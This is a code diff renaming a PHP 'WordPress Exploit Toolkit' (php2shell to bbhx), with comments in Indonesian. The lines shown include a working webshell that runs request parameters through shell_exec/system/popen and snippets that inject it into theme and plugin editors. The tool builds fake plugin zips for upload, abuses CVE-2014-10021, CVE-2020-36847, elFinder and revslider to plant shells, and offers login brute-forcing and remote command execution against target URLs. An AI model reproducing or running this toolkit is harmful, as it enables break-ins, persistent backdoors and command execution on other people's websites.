@@ -1,20 +1,20 @@
 <?php
 /**
- *  php2shell — WordPress Exploit Toolkit
+ *  bbhx — WordPress Exploit Toolkit
  *  =====================================
- *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> php2shell (webshell)
+ *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> bbhx (webshell)
  *
  *  Actions : scan | vuln | enum | brute | shell | cmd | exploit | selftest
  *
  *  Contoh:
- *    php php2shell.php -u http://site.com
- *    php php2shell.php -u http://site.com brute -U admin -P @wordlist.txt
- *    php php2shell.php -u http://site.com shell -U admin -P admin123
- *    php php2shell.php -u http://site.com cmd --cmd "whoami"
+ *    php bbhx.php -u http://site.com
+ *    php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
+ *    php bbhx.php -u http://site.com shell -U admin -P admin123
+ *    php bbhx.php -u http://site.com cmd --cmd "whoami"
  */
 
 // ------------------------------------------------------------------ globals
-define('P2S_VERSION', '1.1.0');
+define('BBHX_VERSION', '2.0.0');
 
 $G = [
     'color' => true,
@@ -77,7 +77,7 @@ class Http {
         $this->timeout = max(5, (int) $timeout);
         $this->ua = $ua !== '' ? $ua
             : 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36';
-        $this->cookieFile = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_' . md5($this->base) . '.jar';
+        $this->cookieFile = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_' . md5($this->base) . '.jar';
         @unlink($this->cookieFile);
     }
 
@@ -550,10 +550,10 @@ function shell_code() {
     return <<<'PHP'
 <?php
 /**
- * php2shell webshell — pakai: ?p2s=<command> atau POST p2s=<command>
+ * bbhx webshell — pakai: ?bbhx=<command> atau POST bbhx=<command>
  */
-if (isset($_GET['p2s']) || isset($_POST['p2s'])) {
-    $cmd = isset($_GET['p2s']) ? $_GET['p2s'] : $_POST['p2s'];
+if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
+    $cmd = isset($_GET['bbhx']) ? $_GET['bbhx'] : $_POST['bbhx'];
     header('Content-Type: text/plain; charset=utf-8');
     $out = null;
     if (function_exists('shell_exec')) { $out = @shell_exec($cmd . ' 2>&1'); }
@@ -564,7 +564,7 @@ if (isset($_GET['p2s']) || isset($_POST['p2s'])) {
         $fh = @popen($cmd . ' 2>&1', 'r');
         if ($fh) { $out = ''; while (!feof($fh)) { $out .= (string) fread($fh, 4096); } pclose($fh); }
     }
-    if ($out === null || $out === false) $out = '[p2s] semua exec function disabled';
+    if ($out === null || $out === false) $out = '[bbhx] semua exec function disabled';
     echo $out;
     exit;
 }
@@ -573,7 +573,7 @@ PHP;
 
 function editor_inline_snippet() {
     return <<<'PHP'
- if (isset($_GET['p2s'])) { $c = $_GET['p2s']; header('Content-Type: text/plain'); if (function_exists('shell_exec')) { echo shell_exec($c . ' 2>&1'); } elseif (function_exists('system')) { system($c . ' 2>&1'); } exit; }
+ if (isset($_GET['bbhx'])) { $c = $_GET['bbhx']; header('Content-Type: text/plain'); if (function_exists('shell_exec')) { echo shell_exec($c . ' 2>&1'); } elseif (function_exists('system')) { system($c . ' 2>&1'); } exit; }
 
 PHP;
 }
@@ -593,12 +593,12 @@ function inject_snippet($content) {
 function editor_snippet() {
     return <<<'PHP'
 
-<?php if (isset($_GET['p2s'])) { $c = $_GET['p2s']; header('Content-Type: text/plain'); if (function_exists('shell_exec')) { echo shell_exec($c . ' 2>&1'); } elseif (function_exists('system')) { system($c . ' 2>&1'); } exit; } ?>
+<?php if (isset($_GET['bbhx'])) { $c = $_GET['bbhx']; header('Content-Type: text/plain'); if (function_exists('shell_exec')) { echo shell_exec($c . ' 2>&1'); } elseif (function_exists('system')) { system($c . ' 2>&1'); } exit; } ?>
 PHP;
 }
 
 function local_shell_file() {
-    $f = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_shell.php';
+    $f = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_shell.php';
     file_put_contents($f, shell_code());
     return $f;
 }
@@ -630,25 +630,25 @@ function zip_store_manual($zipPath, array $files) {
 
 function plugin_zip_file() {
     $code = preg_replace('/^\s*<\?php\s*/', '', shell_code(), 1); // buang tag open (file plugin sudah punya)
-    $main = "<?php\n/**\n * Plugin Name: P2S Shell\n * Description: php2shell webshell (generated)\n * Version: 1.0\n * Author: php2shell\n */\n" . $code;
-    $zipPath = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_plugin.zip';
+    $main = "<?php\n/**\n * Plugin Name: BBHX Shell\n * Description: bbhx webshell (generated)\n * Version: 1.0\n * Author: bbhx\n */\n" . $code;
+    $zipPath = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_plugin.zip';
     if (class_exists('ZipArchive')) {
         @unlink($zipPath);
-        $tmpDir = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_plugin_src';
+        $tmpDir = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_plugin_src';
         @mkdir($tmpDir, 0777, true);
-        file_put_contents($tmpDir . DIRECTORY_SEPARATOR . 'p2sshell.php', $main);
+        file_put_contents($tmpDir . DIRECTORY_SEPARATOR . 'bbhxshell.php', $main);
         $z = new ZipArchive();
         $z->open($zipPath, ZipArchive::CREATE | ZipArchive::OVERWRITE);
-        $z->addFile($tmpDir . DIRECTORY_SEPARATOR . 'p2sshell.php', 'p2sshell/p2sshell.php');
+        $z->addFile($tmpDir . DIRECTORY_SEPARATOR . 'bbhxshell.php', 'bbhxshell/bbhxshell.php');
         $z->close();
     } else {
-        zip_store_manual($zipPath, [['p2sshell/p2sshell.php', $main]]);
+        zip_store_manual($zipPath, [['bbhxshell/bbhxshell.php', $main]]);
     }
     return $zipPath;
 }
 
 // ------------------------------------------------------------------ state & verify
-function state_file($base) { return sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_state_' . md5($base) . '.json'; }
+function state_file($base) { return sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_state_' . md5($base) . '.json'; }
 function load_state($base) {
     $f = state_file($base);
     if (!is_file($f)) return [];
@@ -661,8 +661,8 @@ function save_state($base, array $s) {
 
 function verify_shell(Http $h, $url) {
     if (!$url) return false;
-    $r = $h->request($url . (has($url, '?') ? '&' : '?') . 'p2s=' . urlencode('echo P2S_OK'));
-    return $r['code'] === 200 && has($r['body'], 'P2S_OK');
+    $r = $h->request($url . (has($url, '?') ? '&' : '?') . 'bbhx=' . urlencode('echo BBHX_OK'));
+    return $r['code'] === 200 && has($r['body'], 'BBHX_OK');
 }
 
 function get_rest_nonce(Http $h) {
@@ -710,8 +710,8 @@ function try_elfinder(Http $h, $uploadsUrl, $shellName) {
     $url = $upload($rootHash);
     if ($url) return $url;
 
-    // 2) fallback: bikin subfolder p2s lalu upload ke situ
-    $mk = $h->request($connector . '?elFinder=1', http_build_query(['cmd' => 'mkdir', 'name' => 'p2s', 'target' => $rootHash]), null, ['Content-Type: application/x-www-form-urlencoded']);
+    // 2) fallback: bikin subfolder bbhx lalu upload ke situ
+    $mk = $h->request($connector . '?elFinder=1', http_build_query(['cmd' => 'mkdir', 'name' => 'bbhx', 'target' => $rootHash]), null, ['Content-Type: application/x-www-form-urlencoded']);
     $mj = json_decode((string) $mk['body'], true);
     $newHash = $mj['added'][0]['hash'] ?? '';
     if ($newHash !== '') {
@@ -726,7 +726,7 @@ function try_elfinder(Http $h, $uploadsUrl, $shellName) {
 
 /** upload shell via WP Symposium <= 14.11 (CVE-2014-10021): UploadHandler tanpa validasi ekstensi */
 function try_wpsymposium(Http $h, $shellName) {
-    $rand = 'p2s' . bin2hex(random_bytes(5));
+    $rand = 'bbhx' . bin2hex(random_bytes(5));
     $eps = [
         '/wp-content/plugins/wp-symposium/server/php/index.php',
         '/wp-content/plugins/wp-symposium/mobile-files/server/php/index.php',
@@ -756,7 +756,7 @@ function try_wpsymposium(Http $h, $shellName) {
 
 /** upload shell via Simple File List <= 4.2.2 (CVE-2020-36847): .png lolos whitelist -> rename ke .php */
 function try_simplefilelist(Http $h) {
-    $name = 'p2s' . bin2hex(random_bytes(5));
+    $name = 'bbhx' . bin2hex(random_bytes(5));
     $dir = '/wp-content/uploads/simple-file-list/'; // default plugin (bisa beda kalau admin ganti setting)
     $now = (string) time();
     $up = $h->request($h->u('/wp-content/plugins/simple-file-list/ee-upload-engine.php'), null, [
@@ -785,7 +785,7 @@ function try_simplefilelist(Http $h) {
 
 /** zip utk revslider update_plugin: cuma revslider/<shell> (tanpa revslider.php biar plugin asli gak ketimpa) */
 function revslider_zip_file($shellName) {
-    $zipPath = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_revslider.zip';
+    $zipPath = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_revslider.zip';
     $ok = zip_store_manual($zipPath, [['revslider/' . $shellName, shell_code()]]);
     return $ok ? $zipPath : null;
 }
@@ -846,11 +846,11 @@ function try_plugin_upload(Http $h) {
     if ($g['code'] !== 200) return null;
     $page = parse_editor_page($g['body']);
     $files = $page['fields']; // _wpnonce, _wp_http_referer, dst
-    $files['pluginzip'] = new CURLFile(plugin_zip_file(), 'application/zip', 'p2s_plugin.zip');
+    $files['pluginzip'] = new CURLFile(plugin_zip_file(), 'application/zip', 'bbhx_plugin.zip');
     $files['install-plugin-submit'] = 'Install Now';
     $r = $h->request($h->u('/wp-admin/update.php?action=upload-plugin'), null, $files);
     if ($r['code'] === 200 && !has($r['body'], 'wp-upload-form')) {
-        return $h->u('/wp-content/plugins/p2sshell/p2sshell.php');
+        return $h->u('/wp-content/plugins/bbhxshell/bbhxshell.php');
     }
     dbg('plugin upload: code ' . $r['code']);
     return null;
@@ -987,7 +987,7 @@ function try_plugin_editor(Http $h) {
 
 // ------------------------------------------------------------------ acquire shell (orchestrator)
 function acquire_shell(Http $h, array $opts, array $recon = []) {
-    $shellName = $opts['shell'] ?: 'p2s.php';
+    $shellName = $opts['shell'] ?: 'bbhx.php';
     $uploadsUrl = $recon['uploads']['url'] ?? $h->u('/wp-content/uploads/');
 
     // 0) cache / shell lama masih hidup?
@@ -1069,7 +1069,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         }
     } else {
         warn('tidak ada kredensial (-U/-P) dan jalur unauth juga gagal');
-        dim('contoh: php php2shell.php -u ' . $h->base . ' shell -U admin -P <password>');
+        dim('contoh: php bbhx.php -u ' . $h->base . ' shell -U admin -P <password>');
     }
     return null;
 }
@@ -1130,9 +1130,9 @@ function cmd_scan(Http $h, array $opts) {
     }
 
     head('NEXT STEP');
-    dim('php php2shell.php -u ' . $h->base . ' shell -U admin -P admin123');
-    dim('php php2shell.php -u ' . $h->base . ' brute -U admin');
-    dim('php php2shell.php -u ' . $h->base . ' cmd --cmd "whoami"');
+    dim('php bbhx.php -u ' . $h->base . ' shell -U admin -P admin123');
+    dim('php bbhx.php -u ' . $h->base . ' brute -U admin');
+    dim('php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
 
     return ['wp' => $wp, 'plugins' => $plugins, 'themes' => $themes, 'users' => $users, 'uploads' => $uploads, 'misc' => $misc];
 }
@@ -1226,7 +1226,7 @@ function cmd_brute(Http $h, array $opts) {
     if (!$found) bad('tidak ada kombinasi yang cocok');
     foreach ($found as $f) {
         ok($f['user'] . ' : ' . $f['pass']);
-        dim('   -> php php2shell.php -u ' . $h->base . ' shell -U ' . $f['user'] . ' -P ' . $f['pass']);
+        dim('   -> php bbhx.php -u ' . $h->base . ' shell -U ' . $f['user'] . ' -P ' . $f['pass']);
     }
 }
 
@@ -1243,7 +1243,7 @@ function gather_recon(Http $h) {
 }
 
 function cmd_shell(Http $h, array $opts) {
-    head('PHP2SHELL — cari webshell');
+    head('BBHX — cari webshell');
     record('target', $h->base);
     $recon = gather_recon($h);
     $shell = acquire_shell($h, $opts, $recon);
@@ -1257,8 +1257,8 @@ function cmd_shell(Http $h, array $opts) {
     ok($shell['url']);
     say(col('   type : ', 'br'), $shell['type'], 'w');
     if (!empty($shell['user'])) say(col('   user : ', 'br'), $shell['user'], 'w');
-    dim('pakai: ' . $shell['url'] . '?p2s=<command>');
-    dim('atau : php php2shell.php -u ' . $h->base . ' cmd --cmd "whoami"');
+    dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
+    dim('atau : php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
     record('shell', $shell);
 }
 
@@ -1280,7 +1280,7 @@ function cmd_cmd(Http $h, array $opts) {
     }
     head('CMD: ' . $opts['cmd']);
     info('via ' . $shellUrl);
-    $r = $h->request($shellUrl . (has($shellUrl, '?') ? '&' : '?') . 'p2s=' . urlencode($opts['cmd']));
+    $r = $h->request($shellUrl . (has($shellUrl, '?') ? '&' : '?') . 'bbhx=' . urlencode($opts['cmd']));
     if ($r['code'] !== 200) bad('shell merespons code ' . $r['code']);
     if (!$G['json']) fwrite(STDOUT, rtrim($r['body']) . PHP_EOL);
     record('cmd', ['cmd' => $opts['cmd'], 'shell' => $shellUrl, 'output' => $r['body']]);
@@ -1293,7 +1293,7 @@ function cmd_exploit(Http $h, array $opts) {
     if (!$shell) { bad('shell belum dapat'); record('shell', null); exit(1); }
     head('SHELL OK');
     ok($shell['url'] . '  [' . $shell['type'] . ']');
-    dim('pakai: ' . $shell['url'] . '?p2s=<command>');
+    dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
     record('shell', $shell);
 }
 
@@ -1315,7 +1315,7 @@ function cmd_selftest() {
     $okParse = is_array($res) && count($res) === 2 && $res[0]['ok'] === true && $res[1]['ok'] === false;
     $okParse ? ok('parse_multicall OK') : bad('parse_multicall: ' . var_export($res, true));
     // 3) shell code lint
-    $f = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_selftest_shell.php';
+    $f = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_shell.php';
     file_put_contents($f, shell_code());
     exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($f) . ' 2>&1', $o1, $rc1);
     $rc1 === 0 ? ok('shell_code lint OK') : bad('shell_code lint: ' . implode("\n", $o1));
@@ -1325,7 +1325,7 @@ function cmd_selftest() {
     exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($f2) . ' 2>&1', $o2, $rc2);
     $rc2 === 0 ? ok('editor_snippet lint OK') : bad('editor_snippet lint: ' . implode("\n", $o2));
     // 5) manual zip
-    $zp = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'p2s_selftest.zip';
+    $zp = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest.zip';
     zip_store_manual($zp, [['a/b.txt', 'hello']]);
     (is_file($zp) && filesize($zp) > 40) ? ok('manual zip OK (' . filesize($zp) . ' bytes)') : bad('manual zip');
     // 6) plugin zip + lint isi plugin (header + shell code)
@@ -1334,7 +1334,7 @@ function cmd_selftest() {
     if ($okZip) {
         $z = new ZipArchive();
         $okZip = ($z->open($pz) === true);
-        $main = $okZip ? $z->getFromName('p2sshell/p2sshell.php') : false;
+        $main = $okZip ? $z->getFromName('bbhxshell/bbhxshell.php') : false;
         if ($okZip) $z->close();
         if ($main !== false) {
             $f3 = $f . '3';
@@ -1346,14 +1346,14 @@ function cmd_selftest() {
     }
     $okZip ? ok('plugin_zip_file OK (' . filesize($pz) . ' bytes, lint bersih)') : bad('plugin_zip_file');
     // 7) revslider zip: cuma 1 entry revslider/<shell>
-    $rz = revslider_zip_file('p2s.php');
+    $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
     if ($okRz) {
         $z = new ZipArchive();
         $okRz = ($z->open($rz) === true);
         $names = [];
         if ($okRz) { for ($i = 0; $i < $z->numFiles; $i++) $names[] = $z->getNameIndex($i); $z->close(); }
-        $okRz = (count($names) === 1 && $names[0] === 'revslider/p2s.php');
+        $okRz = (count($names) === 1 && $names[0] === 'revslider/bbhx.php');
         if (!$okRz) bad('revslider_zip_file isi: ' . implode(', ', $names));
     }
     $okRz ? ok('revslider_zip_file OK (' . filesize($rz) . ' bytes)') : bad('revslider_zip_file');
@@ -1374,10 +1374,10 @@ function cmd_selftest() {
 
 // ------------------------------------------------------------------ args & main
 function usage() {
-    $t = "\n  php2shell v" . P2S_VERSION . " — WordPress Exploit Toolkit (konsep: php2shell)\n" . <<<TXT
+    $t = "\n  bbhx v" . BBHX_VERSION . " — WordPress Exploit Toolkit (konsep: bbhx)\n" . <<<TXT
 
   Pemakaian:
-    php php2shell.php -u <url> [action] [options]
+    php bbhx.php -u <url> [action] [options]
 
   Actions:
     scan      Recon lengkap + ringkasan vuln (default)
@@ -1395,7 +1395,7 @@ function usage() {
     -U, --user U1,U2      username (boleh @file.txt)
     -P, --pass P1,P2      password  (boleh @file.txt)
         --cmd CMD         command untuk action cmd
-        --shell-name N    nama webshell (default: p2s.php)
+        --shell-name N    nama webshell (default: bbhx.php)
         --shell-url URL   pakai shell yang sudah ada
         --timeout N       timeout HTTP (default 20)
         --ua STRING       custom user agent
@@ -1405,12 +1405,12 @@ function usage() {
     -h, --help            bantuan ini
 
   Contoh:
-    php php2shell.php -u http://site.com
-    php php2shell.php -u http://site.com --path /blog vuln
-    php php2shell.php -u http://site.com brute -U admin -P @wordlist.txt
-    php php2shell.php -u http://site.com shell -U admin -P admin123
-    php php2shell.php -u http://site.com cmd --cmd "whoami"
-    php php2shell.php -u http://site.com exploit -U admin -P admin123
+    php bbhx.php -u http://site.com
+    php bbhx.php -u http://site.com --path /blog vuln
+    php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
+    php bbhx.php -u http://site.com shell -U admin -P admin123
+    php bbhx.php -u http://site.com cmd --cmd "whoami"
+    php bbhx.php -u http://site.com exploit -U admin -P admin123
 
 TXT;
     fwrite(STDOUT, col($t, 'w') . PHP_EOL);
@@ -1419,7 +1419,7 @@ TXT;
 function parse_args(array $argv) {
     $opts = [
         'url' => null, 'path' => '', 'action' => null,
-        'cmd' => null, 'shell' => 'p2s.php', 'shell_url' => null,
+        'cmd' => null, 'shell' => 'bbhx.php', 'shell_url' => null,
         'users' => [], 'pass' => [],
         'timeout' => 20, 'ua' => '',
         'json' => false, 'color' => true, 'debug' => false, 'help' => false,
@@ -1434,7 +1434,7 @@ function parse_args(array $argv) {
         elseif ($a === '-U' || $a === '--user') { $opts['users'] = array_merge($opts['users'], arr($argv[++$i] ?? '')); }
         elseif ($a === '-P' || $a === '--pass') { $opts['pass'] = array_merge($opts['pass'], arr($argv[++$i] ?? '')); }
         elseif ($a === '--cmd') { $opts['cmd'] = (string) ($argv[++$i] ?? ''); }
-        elseif ($a === '--shell-name') { $opts['shell'] = (string) ($argv[++$i] ?? 'p2s.php'); }
+        elseif ($a === '--shell-name') { $opts['shell'] = (string) ($argv[++$i] ?? 'bbhx.php'); }
         elseif ($a === '--shell-url') { $opts['shell_url'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--timeout') { $opts['timeout'] = (int) ($argv[++$i] ?? 20); }
         elseif ($a === '--ua') { $opts['ua'] = (string) ($argv[++$i] ?? ''); }
@@ -1465,8 +1465,8 @@ $url .= $opts['path'];
 $h = new Http($url, $opts['timeout'], $opts['ua']);
 $action = $opts['action'] ?: 'scan';
 
-if (!$G['json']) fwrite(STDOUT, col("  php2shell v" . P2S_VERSION . " :: WordPress Exploit Toolkit\n", 'br') . PHP_EOL);
-record('tool', ['name' => 'php2shell', 'version' => P2S_VERSION]);
+if (!$G['json']) fwrite(STDOUT, col("  bbhx v" . BBHX_VERSION . " :: WordPress Exploit Toolkit\n", 'br') . PHP_EOL);
+record('tool', ['name' => 'bbhx', 'version' => BBHX_VERSION]);
 
 try {
     switch ($action) {
